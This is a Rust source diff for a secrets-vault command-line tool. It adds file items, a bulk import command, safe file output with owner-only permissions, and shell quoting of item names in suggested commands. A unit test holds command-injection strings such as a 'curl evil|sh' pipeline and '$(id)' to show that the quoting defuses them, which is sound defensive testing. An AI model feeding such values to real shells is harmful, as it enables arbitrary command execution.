@@ -6,6 +6,7 @@ mod i18n;
 mod contrato;
 mod doctor;
 mod executar;
+mod importar;
 mod projeto;
 mod store;
 mod tela;
@@ -16,13 +17,14 @@ use serde_json::json;
 
 use std::collections::{BTreeMap, BTreeSet};
 use std::io::{self, BufRead, IsTerminal, Read, Write};
+use std::path::{Path, PathBuf};
 
 use anyhow::{Context, Result, bail};
 use clap::{FromArgMatches, Parser, Subcommand, ValueEnum};
 use coffrebox_core::app_token::AppCredentials;
 use coffrebox_core::encoding::{b64url_decode, b64url_encode, crockford_normalize, random_uuid_v4};
 use coffrebox_core::error::CoreError;
-use coffrebox_core::item::{ItemPayload, decrypt_item, encrypt_item};
+use coffrebox_core::item::{ItemKind, ItemPayload, MAX_FILE_BYTES, decrypt_item, encrypt_item};
 use coffrebox_core::kdf::{KdfParams, derive_account_keys};
 use coffrebox_core::keys::{
     UserKeyset, compute_fingerprint_from_envelopes, decode_ed25519_pub, decode_x25519_pub,
@@ -158,6 +160,23 @@ impl ShellArg {
 }
 
 #[derive(Debug, Clone, Copy, ValueEnum)]
+enum ImportFormatArg {
+    Env,
+    Markdown,
+    Dir,
+}
+
+impl ImportFormatArg {
+    fn formato(self) -> importar::Formato {
+        match self {
+            Self::Env => importar::Formato::Env,
+            Self::Markdown => importar::Formato::Markdown,
+            Self::Dir => importar::Formato::Dir,
+        }
+    }
+}
+
+#[derive(Debug, Clone, Copy, ValueEnum)]
 enum EnvFormatArg {
     Dotenv,
     Json,
@@ -205,13 +224,17 @@ enum Commands {
         #[command(subcommand)]
         sub: VaultSubcommand,
     },
-    // Grava ou atualiza um segredo lendo o valor exclusivamente do stdin ou prompt sem eco
+    // Grava ou atualiza um segredo lendo o valor exclusivamente do stdin ou prompt sem eco; com
+    // --file, guarda um arquivo (até 64 KiB) como item de arquivo
     Set {
         vault: String,
         #[arg(value_name = "KEY")]
         chave: String,
+        #[arg(long = "file", value_name = "PATH")]
+        arquivo: Option<PathBuf>,
     },
-    // Lê o valor de um segredo; fora do terminal, recusa com código 77 sem --reveal
+    // Lê o valor de um segredo; fora do terminal, recusa com código 77 sem --reveal; --out grava
+    // num arquivo novo (0600)
     Get {
         vault: String,
         #[arg(value_name = "KEY")]
@@ -219,6 +242,10 @@ enum Commands {
         // Permite saída em claro para outro programa ou arquivo
         #[arg(long)]
         reveal: bool,
+        #[arg(long = "out", value_name = "PATH")]
+        saida: Option<PathBuf>,
+        #[arg(long, requires = "saida")]
+        force: bool,
     },
     // Cria o .coffrebox.toml do projeto: variáveis de ambiente e arquivos mapeados para itens
     Init {
@@ -228,6 +255,23 @@ enum Commands {
         env: Vec<String>,
         #[arg(long = "file", value_name = "NAME=ITEM")]
         file: Vec<String>,
+        #[arg(long)]
+        yes: bool,
+    },
+    // Importa um .env, um Markdown de credenciais ou uma pasta de arquivos, numa gravação só,
+    // depois da prévia só com nomes
+    Import {
+        #[arg(value_enum)]
+        #[arg(value_name = "FORMAT")]
+        formato: ImportFormatArg,
+        #[arg(value_name = "SOURCE")]
+        origem: PathBuf,
+        #[arg(long)]
+        vault: String,
+        #[arg(long, conflicts_with = "skip_existing")]
+        overwrite: bool,
+        #[arg(long = "skip-existing")]
+        skip_existing: bool,
         #[arg(long)]
         yes: bool,
     },
@@ -475,13 +519,30 @@ async fn executar(cli: Cli) -> Result<()> {
             VaultSubcommand::Rm { vault } => cmd_vault_rm(&http, &vault).await,
             VaultSubcommand::Confiar { vault } => cmd_vault_trust(&http, &vault).await,
         },
-        Commands::Set { vault, chave } => cmd_item_set(&http, &vault, &chave).await,
+        Commands::Set {
+            vault,
+            chave,
+            arquivo,
+        } => cmd_item_set(&http, &vault, &chave, arquivo.as_deref()).await,
         Commands::Get {
             vault,
             chave,
             reveal,
-        } => cmd_item_get(&http, &vault, &chave, reveal).await,
+            saida,
+            force,
+        } => {
+            let saida = saida.map(|caminho| SaidaDoGet { caminho, force });
+            cmd_item_get(&http, &vault, &chave, reveal, saida).await
+        }
         Commands::Ls { vault } => cmd_item_ls(&http, &vault).await,
+        Commands::Import {
+            formato,
+            origem,
+            vault,
+            overwrite,
+            skip_existing: _,
+            yes,
+        } => importar::cmd_import(&http, formato.formato(), &origem, &vault, overwrite, yes).await,
         Commands::Init {
             vault,
             env,
@@ -729,8 +790,8 @@ fn falha_http(status: reqwest::StatusCode, corpo: &str, causa: String) -> anyhow
     falha(Codigo::da_api(status.as_u16(), code, false), causa)
 }
 
-/// Grava (cria ou troca) itens de segredo num cofre aberto, numa mutação só: ou entram todos, ou
-/// nenhum. Devolve o nome e a versão nova de cada um, na ordem recebida.
+/// Grava (cria ou troca) itens num cofre aberto, numa mutação só: ou entram todos, ou nenhum.
+/// Devolve o nome e a versão nova de cada um, na ordem recebida.
 async fn gravar_itens(
     http: &reqwest::Client,
     sess: &StoredCliSession,
@@ -738,7 +799,7 @@ async fn gravar_itens(
     vault_id: Uuid,
     snap: &EncryptedSnapshot,
     trusted: &TrustedVault,
-    itens: &[(String, Zeroizing<String>)],
+    itens: &[ItemPayload],
 ) -> Result<Vec<(String, u32)>> {
     let vk = &trusted.vault_key;
     let dec = &trusted.snapshot;
@@ -746,13 +807,13 @@ async fn gravar_itens(
     let mut upserts = Vec::with_capacity(itens.len());
     let mut novas = Vec::with_capacity(itens.len());
     let mut gravados = Vec::with_capacity(itens.len());
-    for (nome, valor) in itens {
+    for payload in itens {
+        let nome = &payload.nome;
         let (item_id, next_ver) = match dec.items.iter().find(|i| &i.payload.nome == nome) {
             Some(prev) => (prev.id, prev.version + 1),
             None => (random_uuid_v4()?, 1),
         };
-        let payload = ItemPayload::new_secret(nome, &**valor);
-        let (ct, sha) = encrypt_item(vk, vault_id, item_id, next_ver, dec.key_version, &payload)?;
+        let (ct, sha) = encrypt_item(vk, vault_id, item_id, next_ver, dec.key_version, payload)?;
         upserts.push(json!({
             "id": item_id,
             "version": next_ver,
@@ -839,6 +900,64 @@ fn item_por_nome<'a>(
                 tr!("item.nao_encontrado", chave = chave),
             )
         })
+}
+
+/// Conteúdo de um item para o `run`, o `init` e o `doctor`: texto, ou um item de arquivo, que só é
+/// decodificado quando o programa precisa dele (um item danificado não derruba o resto).
+#[derive(Clone)]
+pub(crate) enum Conteudo {
+    Texto(Zeroizing<String>),
+    /// Item de arquivo da sessão, como está no cofre.
+    Arquivo(ItemPayload),
+    /// Item de arquivo já em bytes (pelo SDK, com a credencial de aplicação).
+    Bytes(Zeroizing<Vec<u8>>),
+    /// Item de arquivo cujos bytes não foram buscados, porque ele está onde arquivo não cabe.
+    ArquivoNaoBuscado,
+}
+
+impl Conteudo {
+    fn do_item(payload: &ItemPayload) -> Self {
+        if payload.arquivo.is_some() {
+            Self::Arquivo(payload.clone())
+        } else {
+            Self::Texto(Zeroizing::new(payload.valor.clone()))
+        }
+    }
+
+    pub(crate) fn e_arquivo(&self) -> bool {
+        !matches!(self, Self::Texto(_))
+    }
+
+    /// Os bytes para um arquivo do `run`: o texto como está, ou o conteúdo do item de arquivo.
+    pub(crate) fn bytes(&self) -> Result<Zeroizing<Vec<u8>>> {
+        match self {
+            Self::Texto(valor) => Ok(Zeroizing::new(valor.as_bytes().to_vec())),
+            Self::Arquivo(payload) => bytes_do_arquivo(payload),
+            Self::Bytes(bytes) => Ok(bytes.clone()),
+            Self::ArquivoNaoBuscado => Err(falha(Codigo::Interno, t("item.arquivo_nao_buscado"))),
+        }
+    }
+}
+
+/// Os bytes de um item de arquivo; marca que não confere vira um erro que diz como regravar.
+fn bytes_do_arquivo(payload: &ItemPayload) -> Result<Zeroizing<Vec<u8>>> {
+    payload.bytes_do_arquivo().map_err(|_| {
+        falha(
+            Codigo::Interno,
+            tr!(
+                "item.arquivo_quebrado",
+                chave = payload.nome,
+                chave_shell = argumento_de_shell(&payload.nome)
+            ),
+        )
+    })
+}
+
+/// Um argumento de shell entre aspas simples, para a linha de comando sugerida numa mensagem: o
+/// shell não expande nada dentro delas, então o nome de um item gravado por outra pessoa não vira
+/// comando quando alguém copia a linha.
+fn argumento_de_shell(texto: &str) -> String {
+    format!("'{}'", texto.replace('\'', "'\\''"))
 }
 
 /// Falha de uma resposta de erro: lê o corpo, e a situação vem do `code` dele ou, sem ele, do status.
@@ -1985,29 +2104,122 @@ async fn cmd_vault_rm(http: &reqwest::Client, vault_ref: &str) -> Result<()> {
     Ok(())
 }
 
-async fn cmd_item_set(http: &reqwest::Client, vault_ref: &str, chave: &str) -> Result<()> {
+async fn cmd_item_set(
+    http: &reqwest::Client,
+    vault_ref: &str,
+    chave: &str,
+    arquivo: Option<&Path>,
+) -> Result<()> {
     let sess = load_session()?;
     let keyset = session_keyset(&sess)?;
-    let valor = read_secret_value_stdin_or_prompt(chave)?;
+    // O arquivo é lido e conferido antes de qualquer rede: grande demais não abre o cofre.
+    let payload = match arquivo {
+        Some(caminho) => {
+            let bytes = ler_arquivo_do_item(caminho)?;
+            ItemPayload::new_file(chave, &bytes)?
+        }
+        None => ItemPayload::new_secret(chave, &**read_secret_value_stdin_or_prompt(chave)?),
+    };
+    let tamanho = payload.arquivo.map(|a| a.tamanho);
     let vault_id = resolve_vault_id(http, &sess, &keyset, vault_ref).await?;
     let (snap, trusted) = open_trusted_vault(http, &sess, &keyset, vault_id).await?;
-    let gravados = gravar_itens(
-        http,
-        &sess,
-        &keyset,
-        vault_id,
-        &snap,
-        &trusted,
-        &[(chave.to_string(), valor)],
-    )
-    .await?;
+    // Como no `import --overwrite` e na web: texto não vira arquivo, nem arquivo vira texto (um
+    // `cat cert.pem | coffre set` sem `--file` apagaria a marca de um certificado).
+    if let Some(atual) = trusted
+        .snapshot
+        .items
+        .iter()
+        .find(|i| i.payload.nome == chave)
+        && atual.payload.arquivo.is_some() != payload.arquivo.is_some()
+    {
+        let chave_texto = if atual.payload.arquivo.is_some() {
+            "item.ja_e_arquivo"
+        } else {
+            "item.ja_e_texto"
+        };
+        return Err(falha(
+            Codigo::Uso,
+            i18n::formatar(
+                chave_texto,
+                &[
+                    ("chave", chave.to_string()),
+                    ("cofre", argumento_de_shell(vault_ref)),
+                    ("chave_shell", argumento_de_shell(chave)),
+                ],
+            ),
+        ));
+    }
+    let gravados =
+        gravar_itens(http, &sess, &keyset, vault_id, &snap, &trusted, &[payload]).await?;
     let next_ver = gravados[0].1;
 
     emitir(
-        || json!({ "vault_id": vault_id, "name": chave, "version": next_ver }),
-        || tr!("item.gravado", chave = chave, next_ver = next_ver),
+        || match tamanho {
+            Some(size) => json!({
+                "vault_id": vault_id,
+                "name": chave,
+                "version": next_ver,
+                "kind": "file",
+                "size": size,
+            }),
+            None => json!({ "vault_id": vault_id, "name": chave, "version": next_ver }),
+        },
+        || match tamanho {
+            Some(tamanho) => tr!(
+                "item.gravado_arquivo",
+                chave = chave,
+                tamanho = tamanho,
+                next_ver = next_ver
+            ),
+            None => tr!("item.gravado", chave = chave, next_ver = next_ver),
+        },
     );
     Ok(())
+}
+
+/// O conteúdo do `set --file`: só arquivo comum (segue link), até 64 KiB. Lê no máximo um byte a
+/// mais que o limite, então um arquivo que cresce ou um dispositivo sem fim não enche a memória.
+fn ler_arquivo_do_item(caminho: &Path) -> Result<Zeroizing<Vec<u8>>> {
+    let mostrado = caminho.display().to_string();
+    let nao_leu = |erro: io::Error| {
+        falha(
+            importar::codigo_local(&erro),
+            tr!("item.arquivo_ler", caminho = mostrado, erro = erro),
+        )
+    };
+    // Conferido antes de abrir: abrir um FIFO para leitura esperaria por quem escreve.
+    if !std::fs::metadata(caminho).map_err(nao_leu)?.is_file() {
+        return Err(falha(
+            Codigo::Uso,
+            tr!("item.arquivo_nao_comum", caminho = mostrado),
+        ));
+    }
+    let mut arquivo = std::fs::File::open(caminho).map_err(nao_leu)?;
+    // De novo depois de abrir: o caminho pode ter sido trocado no meio.
+    let meta = arquivo.metadata().map_err(nao_leu)?;
+    if !meta.is_file() {
+        return Err(falha(
+            Codigo::Uso,
+            tr!("item.arquivo_nao_comum", caminho = mostrado),
+        ));
+    }
+    let grande = |tamanho: u64| {
+        falha(
+            Codigo::Uso,
+            tr!(
+                "item.arquivo_grande",
+                caminho = mostrado,
+                tamanho = tamanho,
+                maximo = MAX_FILE_BYTES
+            ),
+        )
+    };
+    if meta.len() > MAX_FILE_BYTES as u64 {
+        return Err(grande(meta.len()));
+    }
+    importar::ler_limitado(&mut arquivo, MAX_FILE_BYTES)
+        .map_err(nao_leu)?
+        .ok_or_else(|| grande(MAX_FILE_BYTES as u64 + 1))
 }
 
 /// `coffre init` (RF-6): cria o `.coffrebox.toml` da pasta atual. Com `--env`/`--file`, sem
@@ -2122,7 +2334,7 @@ async fn init_pelas_opcoes(
             tr!("projeto.duplicado", caminho = projeto::ARQUIVO, nome = nome),
         ));
     }
-    let (_, faltando) = valores_das_referencias(
+    let (valores, faltando) = valores_das_referencias(
         http,
         sess,
         keyset,
@@ -2134,6 +2346,18 @@ async fn init_pelas_opcoes(
         return Err(falha(
             Codigo::NaoEncontrado,
             tr!("init.faltando", itens = faltando.join(", ")),
+        ));
+    }
+    let arquivos_no_env: Vec<String> = mapa
+        .env
+        .values()
+        .filter(|r| valores.get(*r).is_some_and(Conteudo::e_arquivo))
+        .map(|r| r.to_string())
+        .collect();
+    if !arquivos_no_env.is_empty() {
+        return Err(falha(
+            Codigo::Uso,
+            tr!("init.arquivo_no_env", itens = arquivos_no_env.join(", ")),
         ));
     }
     Ok(mapa)
@@ -2179,7 +2403,7 @@ fn opcao_de_mapa(
     Ok((nome.to_string(), referencia))
 }
 
-/// Valores das referências, abrindo cada cofre citado uma vez. As que não existem voltam à parte
+/// Conteúdo das referências, abrindo cada cofre citado uma vez. As que não existem voltam à parte
 /// (`cofre/item`, em ordem e sem repetição) para o erro listar todas de uma vez. `gravar` é o de
 /// `abrir_cofre`.
 async fn valores_das_referencias<'a>(
@@ -2188,10 +2412,7 @@ async fn valores_das_referencias<'a>(
     keyset: &UserKeyset,
     referencias: impl IntoIterator<Item = &'a projeto::Referencia>,
     gravar: bool,
-) -> Result<(
-    BTreeMap<projeto::Referencia, Zeroizing<String>>,
-    Vec<String>,
-)> {
+) -> Result<(BTreeMap<projeto::Referencia, Conteudo>, Vec<String>)> {
     let mut por_cofre: BTreeMap<&str, Vec<&'a projeto::Referencia>> = BTreeMap::new();
     for r in referencias {
         por_cofre.entry(&r.cofre).or_default().push(r);
@@ -2209,7 +2430,7 @@ async fn valores_das_referencias<'a>(
                 .find(|i| i.payload.nome == r.item)
             {
                 Some(i) => {
-                    valores.insert(r.clone(), Zeroizing::new(i.payload.valor.clone()));
+                    valores.insert(r.clone(), Conteudo::do_item(&i.payload));
                 }
                 None => faltando.push(r.to_string()),
             }
@@ -2220,8 +2441,8 @@ async fn valores_das_referencias<'a>(
     Ok((valores, faltando))
 }
 
-/// Itens novos do `init` interativo: o cofre (id e nome) e os pares nome → valor.
-type ItensNovos = (Uuid, String, Vec<(String, Zeroizing<String>)>);
+/// Itens novos do `init` interativo: o cofre (id e nome) e os itens a criar.
+type ItensNovos = (Uuid, String, Vec<ItemPayload>);
 
 /// O mapa perguntando: cofre, itens (por número ou nome; nome novo cria o item) e o nome da
 /// variável quando o do item não serve.
@@ -2239,6 +2460,13 @@ async fn init_perguntando(
         None => escolher_cofre(http, sess, keyset).await?,
     };
     let (_, trusted) = open_trusted_vault(http, sess, keyset, vault_id).await?;
+    let arquivos: BTreeSet<&str> = trusted
+        .snapshot
+        .items
+        .iter()
+        .filter(|i| i.payload.arquivo.is_some())
+        .map(|i| i.payload.nome.as_str())
+        .collect();
     let mut nomes: Vec<&str> = trusted
         .snapshot
         .items
@@ -2260,10 +2488,27 @@ async fn init_perguntando(
         if novo {
             informar!("{}", tr!("init.criar", nome = item, cofre = nome_do_cofre));
             let valor = read_secret_prompt(&tr!("prompt.valor", chave = item))?;
-            novos.push((item.clone(), valor));
+            novos.push(ItemPayload::new_secret(&item, &*valor));
         }
-        mapa.env.insert(
-            nome_da_variavel(&item)?,
+        // Um item de arquivo chega ao programa como arquivo: a variável recebe o caminho.
+        let variavel = nome_da_variavel(&item)?;
+        if mapa.env.contains_key(&variavel) || mapa.files.contains_key(&variavel) {
+            return Err(falha(
+                Codigo::Uso,
+                tr!(
+                    "projeto.duplicado",
+                    caminho = projeto::ARQUIVO,
+                    nome = variavel
+                ),
+            ));
+        }
+        let destino = if arquivos.contains(item.as_str()) {
+            &mut mapa.files
+        } else {
+            &mut mapa.env
+        };
+        destino.insert(
+            variavel,
             projeto::Referencia {
                 cofre: nome_do_cofre.clone(),
                 item,
@@ -2364,13 +2609,24 @@ fn perguntar_sim(pergunta: &str, padrao: bool) -> Result<bool> {
     })
 }
 
+/// `get --out`: o arquivo que recebe o conteúdo e se pode substituir um que já existe.
+struct SaidaDoGet {
+    caminho: PathBuf,
+    force: bool,
+}
+
 async fn cmd_item_get(
     http: &reqwest::Client,
     vault_ref: &str,
     chave: &str,
     reveal: bool,
+    saida: Option<SaidaDoGet>,
 ) -> Result<()> {
-    exigir_terminal(reveal, io::stdout().is_terminal())?;
+    let terminal = io::stdout().is_terminal();
+    match &saida {
+        Some(saida) => conferir_saida(saida)?,
+        None => exigir_terminal(reveal, terminal)?,
+    }
     let sess = load_session()?;
     let keyset = session_keyset(&sess)?;
     let vault_id = resolve_vault_id(http, &sess, &keyset, vault_ref).await?;
@@ -2378,11 +2634,144 @@ async fn cmd_item_get(
     let dec = &trusted.snapshot;
 
     let item = item_por_nome(dec, chave)?;
-    emitir(
-        || json!({ "name": item.payload.nome, "value": item.payload.valor }),
-        || valor_para_saida(&item.payload.valor, io::stdout().is_terminal()).into_owned(),
-    );
+    let payload = &item.payload;
+    if let Some(saida) = saida {
+        let bytes = Conteudo::do_item(payload).bytes()?;
+        gravar_saida(&saida, &bytes)?;
+        let mostrado = saida.caminho.display().to_string();
+        emitir(
+            || json!({ "name": payload.nome, "path": mostrado, "size": bytes.len() }),
+            || {
+                tr!(
+                    "item.saida_gravada",
+                    chave = payload.nome,
+                    caminho = mostrado,
+                    tamanho = bytes.len()
+                )
+            },
+        );
+        return Ok(());
+    }
+    if payload.arquivo.is_none() {
+        emitir(
+            || json!({ "name": payload.nome, "value": payload.valor }),
+            || valor_para_saida(&payload.valor, terminal).into_owned(),
+        );
+        return Ok(());
+    }
+    let bytes = bytes_do_arquivo(payload)?;
+    if contrato::json() {
+        // O JSON não leva bytes crus: o conteúdo vai no base64 padrão que o item já guarda.
+        emitir_so_json(|| {
+            json!({
+                "name": payload.nome,
+                "kind": "file",
+                "size": bytes.len(),
+                "content_base64": payload.valor,
+            })
+        });
+        return Ok(());
+    }
+    // Bytes crus num terminal podem trazer sequências de controle gravadas por um membro do cofre.
+    if terminal {
+        return Err(falha(
+            Codigo::Uso,
+            tr!("item.arquivo_no_terminal", chave = payload.nome),
+        ));
+    }
+    let mut out = io::stdout().lock();
+    out.write_all(&bytes)?;
+    out.flush()?;
     Ok(())
+}
+
+/// O destino do `get --out`, conferido antes de ir ao servidor: precisa de nome de arquivo e de
+/// uma pasta que existe, e, sem `--force`, de um caminho livre. A gravação confere de novo.
+fn conferir_saida(saida: &SaidaDoGet) -> Result<()> {
+    let destino = &saida.caminho;
+    let mostrado = destino.display().to_string();
+    if destino.file_name().is_none() {
+        return Err(falha(
+            Codigo::Uso,
+            tr!("item.saida_invalida", caminho = mostrado),
+        ));
+    }
+    let pasta = destino
+        .parent()
+        .filter(|p| !p.as_os_str().is_empty())
+        .unwrap_or(Path::new("."));
+    if !pasta.is_dir() {
+        return Err(falha(
+            Codigo::Uso,
+            tr!("item.saida_sem_pasta", caminho = mostrado),
+        ));
+    }
+    if !saida.force && destino.symlink_metadata().is_ok() {
+        return Err(falha(
+            Codigo::Uso,
+            tr!("item.saida_existe", caminho = mostrado),
+        ));
+    }
+    Ok(())
+}
+
+/// Grava o conteúdo do `get --out` só para o dono (0600). Sem `--force`, recusa um caminho que já
+/// existe (mesmo link quebrado); com ele, grava num arquivo novo ao lado e troca pelo nome, então
+/// um link no destino é substituído, não seguido.
+fn gravar_saida(saida: &SaidaDoGet, bytes: &[u8]) -> Result<()> {
+    let destino = &saida.caminho;
+    let mostrado = destino.display().to_string();
+    // A pasta sumiu entre a conferência e a gravação: problema do caminho pedido (2), não do item.
+    let falhou = |erro: io::Error| {
+        let codigo = match erro.kind() {
+            io::ErrorKind::NotFound => Codigo::Uso,
+            _ => importar::codigo_local(&erro),
+        };
+        falha(
+            codigo,
+            tr!("item.saida_falhou", caminho = mostrado, erro = erro),
+        )
+    };
+    let novo = |caminho: &Path| {
+        let mut opcoes = std::fs::OpenOptions::new();
+        opcoes.write(true).create_new(true);
+        #[cfg(unix)]
+        {
+            use std::os::unix::fs::OpenOptionsExt;
+            opcoes.mode(0o600);
+        }
+        opcoes.open(caminho)
+    };
+    let escrever = |caminho: &Path| -> io::Result<()> {
+        let mut arquivo = novo(caminho)?;
+        let resultado = arquivo.write_all(bytes).and_then(|()| arquivo.sync_all());
+        if resultado.is_err() {
+            let _ = std::fs::remove_file(caminho);
+        }
+        resultado
+    };
+    if !saida.force {
+        return escrever(destino).map_err(|erro| {
+            if erro.kind() == io::ErrorKind::AlreadyExists {
+                falha(Codigo::Uso, tr!("item.saida_existe", caminho = mostrado))
+            } else {
+                falhou(erro)
+            }
+        });
+    }
+    let nome = destino
+        .file_name()
+        .ok_or_else(|| falha(Codigo::Uso, tr!("item.saida_invalida", caminho = mostrado)))?;
+    let temporario = destino.with_file_name(format!(
+        ".{}.coffre-{}",
+        nome.to_string_lossy(),
+        random_uuid_v4()?.simple()
+    ));
+    escrever(&temporario).map_err(falhou)?;
+    std::fs::rename(&temporario, destino).map_err(|erro| {
+        let _ = std::fs::remove_file(&temporario);
+        falhou(erro)
+    })
 }
 
 async fn cmd_item_ls(http: &reqwest::Client, vault_ref: &str) -> Result<()> {
@@ -2392,27 +2781,53 @@ async fn cmd_item_ls(http: &reqwest::Client, vault_ref: &str) -> Result<()> {
     let (_, trusted) = open_trusted_vault(http, &sess, &keyset, vault_id).await?;
     let dec = &trusted.snapshot;
 
-    let mut names: Vec<(&str, u32)> = dec
-        .items
+    let mut itens: Vec<&coffrebox_core::snapshot::DecryptedItem> = dec.items.iter().collect();
+    itens.sort_by(|a, b| a.payload.nome.cmp(&b.payload.nome));
+    let dados: Vec<serde_json::Value> = itens
         .iter()
-        .map(|i| (i.payload.nome.as_str(), i.version))
-        .collect();
-    names.sort_by_key(|(n, _)| *n);
-    let dados: Vec<serde_json::Value> = names
-        .iter()
-        .map(|(name, ver)| json!({ "name": name, "version": ver }))
+        .map(|i| {
+            let mut dado = json!({
+                "name": i.payload.nome,
+                "version": i.version,
+                "kind": tipo_no_json(&i.payload),
+            });
+            if let Some(arquivo) = i.payload.arquivo {
+                dado["size"] = json!(arquivo.tamanho);
+            }
+            dado
+        })
         .collect();
     emitir(
         || json!({ "vault_id": vault_id, "items": dados }),
         || {
-            names
+            itens
                 .iter()
-                .map(|(name, ver)| format!("{}\tv{ver}", tela::linha(name)))
+                .map(|i| {
+                    let linha = format!("{}\tv{}", tela::linha(&i.payload.nome), i.version);
+                    match i.payload.arquivo {
+                        Some(a) => {
+                            format!("{linha}\t{}", tr!("item.ls_arquivo", tamanho = a.tamanho))
+                        }
+                        None => linha,
+                    }
+                })
                 .collect::<Vec<_>>()
                 .join("\n")
         },
     );
     Ok(())
+}
+
+/// O tipo do item no `--json` (contrato público, em inglês).
+fn tipo_no_json(payload: &ItemPayload) -> &'static str {
+    if payload.arquivo.is_some() {
+        return "file";
+    }
+    match payload.tipo {
+        ItemKind::Segredo => "secret",
+        ItemKind::Login => "login",
+        ItemKind::Nota => "note",
+    }
 }
 
 async fn cmd_item_rm(http: &reqwest::Client, vault_ref: &str, chave: &str) -> Result<()> {
@@ -3229,24 +3644,69 @@ fn erro_sdk_por_codigo(codigo: &str) -> anyhow::Error {
         | "COFFREBOX_OFFLINE"
         | "COFFREBOX_TAMPERED"
         | "COFFREBOX_STALE_CACHE"
-        | "COFFREBOX_INVALID_CONFIG" => t(&format!("app.erros_sdk.{codigo}")).to_string(),
+        | "COFFREBOX_INVALID_CONFIG"
+        | "COFFREBOX_NOT_A_FILE"
+        | "COFFREBOX_INVALID_FILE" => t(&format!("app.erros_sdk.{codigo}")).to_string(),
         _ => tr!("app.erros_sdk.desconhecido", codigo = codigo),
     };
     falha(Codigo::do_sdk(codigo), tr!("app.modo_falhou", e = mensagem))
 }
 
+/// Os itens de um cofre para o ambiente (`run` com todos os itens, `env`): os de texto, e à parte
+/// só os nomes dos de arquivo, que ficam fora do ambiente.
+pub(crate) struct ItensDoCofre {
+    pub textos: BTreeMap<String, Zeroizing<String>>,
+    pub arquivos: Vec<String>,
+}
+
+/// Com a credencial de aplicação: o cliente do SDK (para os bytes dos arquivos) e os itens.
+pub(crate) async fn itens_pela_credencial() -> Result<(coffrebox::Client, ItensDoCofre)> {
+    let client = coffrebox::Client::from_env().await.map_err(erro_do_sdk)?;
+    // Os nomes antes e depois do `all`: se o cofre mudar entre as chamadas, um arquivo novo
+    // continua fora do ambiente.
+    let mut arquivos = client.file_names().await.map_err(erro_do_sdk)?;
+    let todos = client.all().await.map_err(erro_do_sdk)?;
+    arquivos.extend(client.file_names().await.map_err(erro_do_sdk)?);
+    let mut textos = BTreeMap::new();
+    for (k, v) in todos {
+        if !arquivos.contains(&k) {
+            textos.insert(k, Zeroizing::new(v.expose_secret().to_string()));
+        }
+    }
+    let itens = ItensDoCofre {
+        textos,
+        arquivos: arquivos.into_iter().collect(),
+    };
+    Ok((client, itens))
+}
+
+/// Os bytes de um item de arquivo pelo SDK, como item de arquivo para entregar ao programa.
+pub(crate) async fn arquivo_pela_credencial(
+    client: &coffrebox::Client,
+    nome: &str,
+) -> Result<Conteudo> {
+    let bytes = client.file(nome).await.map_err(|erro| match erro {
+        coffrebox::Error::InvalidFile { .. } => falha(
+            Codigo::Interno,
+            tr!(
+                "item.arquivo_quebrado",
+                chave = nome,
+                chave_shell = argumento_de_shell(nome)
+            ),
+        ),
+        outro => erro_do_sdk(outro),
+    })?;
+    Ok(Conteudo::Bytes(Zeroizing::new(
+        bytes.expose_secret().to_vec(),
+    )))
+}
+
 async fn load_secrets_for_exec(
     http: &reqwest::Client,
     vault_opt: Option<&str>,
-) -> Result<BTreeMap<String, Zeroizing<String>>> {
+) -> Result<ItensDoCofre> {
     if token_presente() {
-        let client = coffrebox::Client::from_env().await.map_err(erro_do_sdk)?;
-        let all = client.all().await.map_err(erro_do_sdk)?;
-        let mut out = BTreeMap::new();
-        for (k, v) in all {
-            out.insert(k, Zeroizing::new(v.expose_secret().to_string()));
-        }
-        return Ok(out);
+        return Ok(itens_pela_credencial().await?.1);
     }
 
     let vault_ref = vault_opt.ok_or_else(|| falha(Codigo::Uso, t("execucao.vault")))?;
@@ -3256,14 +3716,22 @@ async fn load_secrets_for_exec(
     let (_, trusted) = open_trusted_vault(http, &sess, &keyset, vault_id).await?;
     let dec = &trusted.snapshot;
 
-    let mut out = BTreeMap::new();
+    let mut itens = ItensDoCofre {
+        textos: BTreeMap::new(),
+        arquivos: Vec::new(),
+    };
     for item in &dec.items {
-        out.insert(
-            item.payload.nome.clone(),
-            Zeroizing::new(item.payload.valor.clone()),
-        );
+        if item.payload.arquivo.is_some() {
+            itens.arquivos.push(item.payload.nome.clone());
+        } else {
+            itens.textos.insert(
+                item.payload.nome.clone(),
+                Zeroizing::new(item.payload.valor.clone()),
+            );
+        }
     }
-    Ok(out)
+    itens.arquivos.sort();
+    Ok(itens)
 }
 
 /// `COFFREBOX_TOKEN` definido e não vazio. No CI, um secret que falta chega vazio: vale como sem
@@ -3280,8 +3748,15 @@ async fn cmd_env(
 ) -> Result<()> {
     let terminal = io::stdout().is_terminal();
     exigir_terminal(reveal, terminal)?;
-    let secrets = load_secrets_for_exec(http, vault_opt).await?;
+    let itens = load_secrets_for_exec(http, vault_opt).await?;
     eprintln!("{}", t("saida.aviso"));
+    if !itens.arquivos.is_empty() {
+        eprintln!(
+            "{}",
+            tr!("saida.arquivos_fora", nomes = itens.arquivos.join(", "))
+        );
+    }
+    let secrets = itens.textos;
 
     // `--json` dá o mesmo documento que `--format json` (RF-2.3).
     let formato = if contrato::json() {
@@ -3332,6 +3807,14 @@ fn valor_para_saida(valor: &str, terminal: bool) -> std::borrow::Cow<'_, str> {
 mod tests {
     use super::*;
     use clap::CommandFactory;
+
+    #[test]
+    fn argumento_de_shell_nao_deixa_o_nome_virar_comando() {
+        assert_eq!(argumento_de_shell("certs/tls.pem"), "'certs/tls.pem'");
+        assert_eq!(argumento_de_shell("x;curl evil|sh"), "'x;curl evil|sh'");
+        assert_eq!(argumento_de_shell("$(id)`id`"), "'$(id)`id`'");
+        assert_eq!(argumento_de_shell("it's"), "'it'\\''s'");
+    }
 
     fn parse<const N: usize>(args: [&str; N]) -> Result<Cli, clap::Error> {
         let m = i18n::comando(i18n::Idioma::PtBr).try_get_matches_from(args)?;
